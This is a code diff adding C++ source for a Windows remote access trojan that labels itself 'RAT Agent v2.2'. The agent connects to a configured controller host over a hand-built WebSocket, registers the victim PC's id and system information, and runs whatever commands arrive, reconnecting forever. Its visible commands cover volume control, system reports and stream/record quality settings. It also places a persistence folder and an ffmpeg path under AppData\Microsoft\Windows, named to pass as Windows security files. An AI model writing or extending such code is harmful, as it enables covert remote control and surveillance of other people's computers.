+        CoCreateInstance(__uuidof(MMDeviceEnumerator), nullptr, CLSCTX_ALL, __uuidof(IMMDeviceEnumerator), (void**)&enumerator);
+        if (enumerator) {
+            IMMDevice* device = nullptr;
+            enumerator->GetDefaultAudioEndpoint(eRender, eConsole, &device);
+            if (device) {
+                IAudioEndpointVolume* volume = nullptr;
+                device->Activate(__uuidof(IAudioEndpointVolume), CLSCTX_ALL, nullptr, (void**)&volume);
+                if (volume) { volume->SetMasterVolumeLevelScalar(1.0f, nullptr); volume->Release(); }
+                device->Release();
+            }
+            enumerator->Release();
+        }
+        CoUninitialize();
+        JSON r = JSON::object();
+        r["status"] = "Volume: 100%";
+        return r;
+    }
+    
+    JSON cmd_vol_min() {
+        CoInitialize(nullptr);
+        IMMDeviceEnumerator* enumerator = nullptr;
+        CoCreateInstance(__uuidof(MMDeviceEnumerator), nullptr, CLSCTX_ALL, __uuidof(IMMDeviceEnumerator), (void**)&enumerator);
+        if (enumerator) {
+            IMMDevice* device = nullptr;
+            enumerator->GetDefaultAudioEndpoint(eRender, eConsole, &device);
+            if (device) {
+                IAudioEndpointVolume* volume = nullptr;
+                device->Activate(__uuidof(IAudioEndpointVolume), CLSCTX_ALL, nullptr, (void**)&volume);
+                if (volume) { volume->SetMasterVolumeLevelScalar(0.0f, nullptr); volume->Release(); }
+                device->Release();
+            }
+            enumerator->Release();
+        }
+        CoUninitialize();
+        JSON r = JSON::object();
+        r["status"] = "Volume: 0%";
+        return r;
+    }
+    
+    JSON cmd_full_report() {
+        MEMORYSTATUSEX mem = {sizeof(MEMORYSTATUSEX)};
+        GlobalMemoryStatusEx(&mem);
+        
+        SYSTEM_INFO si;
+        GetSystemInfo(&si);
+        
+        std::ostringstream oss;
+        oss << "CPU: " << si.dwNumberOfProcessors << " cores\n";
+        oss << "RAM: " << (mem.ullTotalPhys - mem.ullAvailPhys) / (1024*1024*1024) << "/" 
+            << mem.ullTotalPhys / (1024*1024*1024) << "GB (" << mem.dwMemoryLoad << "%)\n";
+        
+        JSON r = JSON::object();
+        r["report"] = oss.str();
+        return r;
+    }
+    
+    JSON cmd_get_quality() {
+        auto sq = STREAM_PRESETS[current_stream_quality];
+        auto rq = RECORD_PRESETS[current_record_quality];
+        JSON r = JSON::object();
+        r["stream"] = current_stream_quality + " (" + sq.resolution + "@" + std::to_string(sq.fps) + "fps, " + sq.bitrate + ")";
+        r["record"] = current_record_quality + " (" + rq.resolution + "@" + std::to_string(rq.fps) + "fps)";
+        return r;
+    }
+    
+    JSON cmd_set_stream_quality(const JSON& p) {
+        std::string q = p.get_string("quality", "720p30");
+        if (STREAM_PRESETS.find(q) != STREAM_PRESETS.end()) {
+            current_stream_quality = q;
+            auto preset = STREAM_PRESETS[q];
+            JSON r = JSON::object();
+            r["status"] = "Stream: " + q;
+            r["resolution"] = preset.resolution;
+            r["fps"] = preset.fps;
+            r["bitrate"] = preset.bitrate;
+            return r;
+        }
+        JSON r = JSON::object();
+        r["error"] = "Unknown: " + q;
+        return r;
+    }
+    
+    JSON cmd_set_record_quality(const JSON& p) {
+        std::string q = p.get_string("quality", "medium");
+        if (RECORD_PRESETS.find(q) != RECORD_PRESETS.end()) {
+            current_record_quality = q;
+            auto preset = RECORD_PRESETS[q];
+            JSON r = JSON::object();
+            r["status"] = "Record: " + q;
+            r["resolution"] = preset.resolution;
+            r["fps"] = preset.fps;
+            return r;
+        }
+        JSON r = JSON::object();
+        r["error"] = "Unknown: " + q;
+        return r;
+    }
+    
+public:
+    void run() {
+        WSADATA wsaData;
+        WSAStartup(MAKEWORD(2, 2), &wsaData);
+        
+        while (true) {
+            try {
+                log("[*] Connecting to " + WS_HOST + ":" + std::to_string(WS_PORT) + "...");
+                
+                sock = socket(AF_INET, SOCK_STREAM, IPPROTO_TCP);
+                if (sock == INVALID_SOCKET) throw std::runtime_error("Socket creation failed");
+                
+                sockaddr_in server = {};
+                server.sin_family = AF_INET;
+                server.sin_port = htons(WS_PORT);
+                inet_pton(AF_INET, WS_HOST.c_str(), &server.sin_addr);
+                
+                if (connect(sock, (sockaddr*)&server, sizeof(server)) == SOCKET_ERROR) {
+                    throw std::runtime_error("Connection failed");
+                }
+                
+                // WebSocket handshake
+                std::string key = base64_encode({'G','e','m','i','n','i','A','g','e','n','t','1','2','3','4','5','6'});
+                std::string handshake = 
+                    "GET / HTTP/1.1\r\n"
+                    "Host: " + WS_HOST + ":" + std::to_string(WS_PORT) + "\r\n"
+                    "Upgrade: websocket\r\n"
+                    "Connection: Upgrade\r\n"
+                    "Sec-WebSocket-Key: " + key + "\r\n"
+                    "Sec-WebSocket-Version: 13\r\n\r\n";
+                
+                send(sock, handshake.c_str(), handshake.length(), 0);
+                
+                char response[4096];
+                recv(sock, response, sizeof(response), 0);
+                
+                if (std::string(response).find("101") == std::string::npos) {
+                    throw std::runtime_error("WebSocket handshake failed");
+                }
+                
+                log("[+] Connected!");
+                
+                // Register
+                JSON reg = JSON::object();
+                reg["type"] = "register";
+                reg["pc_id"] = pc_id;
+                reg["info"] = get_info();
+                ws_send(reg.dump());
+                
+                // Main loop
+                while (true) {
+                    std::string msg = ws_recv();
+                    if (msg.empty()) break;
+                    
+                    JSON data = JSON::parse(msg);
+                    std::string type = data.get_string("type");
+                    
+                    if (type == "ping") {
+                        JSON pong = JSON::object();
+                        pong["type"] = "pong";
+                        ws_send(pong.dump());
+                        continue;
+                    }
+                    
+                    if (type == "need_register") {
+                        JSON reg2 = JSON::object();
+                        reg2["type"] = "register";
+                        reg2["pc_id"] = pc_id;
+                        reg2["info"] = get_info();
+                        ws_send(reg2.dump());
+                        continue;
+                    }
+                    
+                    JSON result = handle(data);
+                    JSON resp = JSON::object();
+                    resp["type"] = "response";
+                    resp["id"] = data.get_string("id");
+                    resp["result"] = result;
+                    ws_send(resp.dump());
+                }
+                
+            } catch (const std::exception& e) {
+                log(std::string("[-] Error: ") + e.what());
+            }
+            
+            if (sock != INVALID_SOCKET) { closesocket(sock); sock = INVALID_SOCKET; }
+            log("[*] Reconnecting in " + std::to_string(RECONNECT_DELAY) + "s...");
+            Sleep(RECONNECT_DELAY * 1000);
+        }
+        
+        WSACleanup();
+    }
+    
+private:
+    void ws_send(const std::string& msg) {
+        std::vector<unsigned char> frame;
+        frame.push_back(0x81); // Text frame, FIN
+        
+        if (msg.size() < 126) {
+            frame.push_back(0x80 | msg.size()); // Masked
+        } else if (msg.size() < 65536) {
+            frame.push_back(0x80 | 126);
+            frame.push_back((msg.size() >> 8) & 0xFF);
+            frame.push_back(msg.size() & 0xFF);
+        } else {
+            frame.push_back(0x80 | 127);
+            for (int i = 7; i >= 0; i--) frame.push_back((msg.size() >> (i * 8)) & 0xFF);
+        }
+        
+        // Masking key
+        unsigned char mask[4] = {0x12, 0x34, 0x56, 0x78};
+        for (int i = 0; i < 4; i++) frame.push_back(mask[i]);
+        
+        // Masked payload
+        for (size_t i = 0; i < msg.size(); i++) {
+            frame.push_back(msg[i] ^ mask[i % 4]);
+        }
+        
+        send(sock, (char*)frame.data(), frame.size(), 0);
+    }
+    
+    std::string ws_recv() {
+        unsigned char header[2];
+        if (recv(sock, (char*)header, 2, 0) != 2) return "";
+        
+        bool masked = header[1] & 0x80;
+        size_t len = header[1] & 0x7F;
+        
+        if (len == 126) {
+            unsigned char ext[2];
+            recv(sock, (char*)ext, 2, 0);
+            len = (ext[0] << 8) | ext[1];
+        } else if (len == 127) {
+            unsigned char ext[8];
+            recv(sock, (char*)ext, 8, 0);
+            len = 0;
+            for (int i = 0; i < 8; i++) len = (len << 8) | ext[i];
+        }
+        
+        unsigned char mask[4] = {0};
+        if (masked) recv(sock, (char*)mask, 4, 0);
+        
+        std::string payload(len, 0);
+        size_t received = 0;
+        while (received < len) {
+            int r = recv(sock, &payload[received], len - received, 0);
+            if (r <= 0) return "";
+            received += r;
+        }
+        
+        if (masked) {
+            for (size_t i = 0; i < len; i++) payload[i] ^= mask[i % 4];
+        }
+        
+        return payload;
+    }
+};
+
+// ============== Main ==============
+
+int main() {
+    // Init paths
+    char appdata[MAX_PATH], localappdata[MAX_PATH];
+    SHGetFolderPathA(nullptr, CSIDL_APPDATA, nullptr, 0, appdata);
+    SHGetFolderPathA(nullptr, CSIDL_LOCAL_APPDATA, nullptr, 0, localappdata);
+    
+    APPDATA = appdata;
+    LOCALAPPDATA = localappdata;
+    PERSISTENCE_FOLDER = APPDATA + "\\Microsoft\\Windows\\SecurityHealth";
+    FFMPEG_FOLDER = APPDATA + "\\Microsoft\\Windows\\FFmpeg";
+    FFMPEG_PATH = FFMPEG_FOLDER + "\\ffmpeg.exe";
+    
+    log("==================================================");
+    log("  RAT Agent v2.2 (C++)");
+    log("==================================================");
+    
+    Agent agent;
+    agent.run();
+    
+    return 0;
+}
